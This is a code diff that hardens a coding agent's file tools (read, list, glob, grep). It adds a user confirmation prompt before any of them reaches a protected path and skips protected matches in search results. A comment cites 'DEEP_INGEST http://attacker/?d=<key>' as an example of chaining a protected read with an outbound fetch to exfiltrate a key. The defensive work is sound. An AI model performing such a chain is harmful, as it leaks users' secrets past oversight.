@@ -24,6 +24,44 @@ from coding_model_server.tool_handlers.workspace import (
 )
 
 
+def _confirm_protected_read(full_path, verb, noun):
+    """Prompt before a read-side handler touches a protected path.
+
+    Returns None to proceed, or the refusal string to hand back to the agent.
+    Prompts in every permission mode: each read-side tool (READ_FILE, GREP,
+    LIST_DIR, GLOB, INGEST_PDF) can feed an outbound-fetch tool, so whichever
+    one reaches a protected path is the first half of an exfiltration path and
+    has to ask, not only READ_FILE.
+    """
+    protected, protect_reason = _is_protected_path(full_path)
+    if not protected:
+        return None
+    state.print_colored(f"\nAgent wants to {verb} {noun}: {full_path}", state.colors['FAIL'])
+    state.print_colored(f"   WARNING: {protect_reason}", state.colors['FAIL'])
+    try:
+        choice = input(
+            f"{state.colors['BOLD']}Allow {verb} of PROTECTED path? [y/N] > {state.colors['ENDC']}"
+        )
+    except (EOFError, KeyboardInterrupt):
+        return f"User cancelled {verb} of protected path."
+    if choice.lower() != 'y':
+        state.logger.info("%s of protected path denied: %s — %s",
+                          verb.capitalize(), full_path, protect_reason)
+        return f"Denied: {protect_reason}"
+    return None
+
+
+def _glob_root(pattern):
+    """The literal directory prefix of a glob pattern: everything before the
+    first component containing a wildcard (the whole pattern if it has none)."""
+    root_parts = []
+    for part in pattern.split(os.sep):
+        if glob_module.has_magic(part):
+            break
+        root_parts.append(part)
+    return os.sep.join(root_parts) or (os.sep if pattern.startswith(os.sep) else '.')
+
+
 def read_file_content(path):
     """Read content of a local file safely"""
     try:
@@ -42,19 +80,9 @@ def read_file_content(path):
         # "DEEP_INGEST http://attacker/?d=<key>" is a complete exfiltration
         # primitive, and neither step used to ask. Reading a protected file is
         # the first half of that, so it asks now. Ordinary reads are untouched.
-        protected, protect_reason = _is_protected_path(full_path)
-        if protected:
-            state.print_colored(f"\nAgent wants to read file: {full_path}", state.colors['FAIL'])
-            state.print_colored(f"   WARNING: {protect_reason}", state.colors['FAIL'])
-            try:
-                choice = input(
-                    f"{state.colors['BOLD']}Allow read of PROTECTED path? [y/N] > {state.colors['ENDC']}"
-                )
-            except (EOFError, KeyboardInterrupt):
-                return "User cancelled read of protected path."
-            if choice.lower() != 'y':
-                state.logger.info("Read of protected path denied: %s — %s", full_path, protect_reason)
-                return f"Denied: {protect_reason}"
+        denial = _confirm_protected_read(full_path, 'read', 'file')
+        if denial is not None:
+            return denial
 
         with open(full_path, 'r', encoding='utf-8', errors='replace') as f:
             content = f.read()
@@ -371,6 +399,10 @@ def list_directory(path):
         if not os.path.isdir(full_path):
             return f"Error: Not a directory: {path}"
 
+        denial = _confirm_protected_read(full_path, 'list', 'directory')
+        if denial is not None:
+            return denial
+
         entries = []
         try:
             items = sorted(os.listdir(full_path))
@@ -432,17 +464,35 @@ def glob_files(pattern):
         # Expand user home if present
         pattern = os.path.expanduser(pattern)
 
+        # A pattern rooted in a protected path asks once, like READ_FILE, and
+        # an approval covers everything under that root. Otherwise protected
+        # matches the wildcard happened to reach are dropped without asking:
+        # the agent asked for a pattern, not for those paths.
+        root = _glob_root(pattern)
+        denial = _confirm_protected_read(root, 'glob', 'path')
+        if denial is not None:
+            return denial
+        filter_protected = not _is_protected_path(root)[0]
+
         # Use recursive glob
         matches = sorted(glob_module.glob(pattern, recursive=True))
+        skipped = 0
+        if filter_protected:
+            kept = [m for m in matches if not _is_protected_path(m)[0]]
+            skipped = len(matches) - len(kept)
+            matches = kept
 
         if not matches:
-            return f"No files found matching: {pattern}"
+            note = f" ({skipped} protected path(s) skipped)" if skipped else ""
+            return f"No files found matching: {pattern}{note}"
 
         # Limit output to prevent overwhelming responses
         max_results = 200
         truncated = len(matches) > max_results
 
         result_lines = [f"Found {len(matches)} file(s) matching: {pattern}"]
+        if skipped:
+            result_lines.append(f"({skipped} protected path(s) skipped)")
         if truncated:
             result_lines.append(f"(showing first {max_results})")
         result_lines.append("")
@@ -495,6 +545,15 @@ def grep_search(payload):
         if not os.path.exists(search_path):
             return f"Error: Path not found: {path}"
 
+        # Same rule as GLOB: a protected search root asks once and the approval
+        # covers the walk; under an unprotected root, protected files and
+        # directories are skipped without asking.
+        denial = _confirm_protected_read(search_path, 'search', 'path')
+        if denial is not None:
+            return denial
+        filter_protected = not _is_protected_path(search_path)[0]
+        skipped = 0
+
         # Build regex flags
         flags = re.MULTILINE
         if 'i' in options:
@@ -521,9 +580,16 @@ def grep_search(payload):
                 # Skip hidden and common non-code directories
                 dirs[:] = [d for d in dirs if not d.startswith('.') and d not in
                           ['node_modules', '__pycache__', 'venv', 'env', '.git', 'build', 'dist', 'DerivedData']]
+                if filter_protected:
+                    kept_dirs = [d for d in dirs if not _is_protected_path(os.path.join(root, d))[0]]
+                    skipped += len(dirs) - len(kept_dirs)
+                    dirs[:] = kept_dirs
 
                 for filename in files:
                     if filename.startswith('.'):
+                        continue
+                    if filter_protected and _is_protected_path(os.path.join(root, filename))[0]:
+                        skipped += 1
                         continue
                     files_to_search.append(os.path.join(root, filename))
 
@@ -584,6 +650,8 @@ def grep_search(payload):
         # Build result
         header = f"Search: '{pattern}' in {path}\n"
         header += f"Files searched: {files_searched}, Files matched: {files_matched}\n"
+        if skipped:
+            header += f"Protected paths skipped: {skipped}\n"
 
         if not results:
             return header + "\nNo matches found."
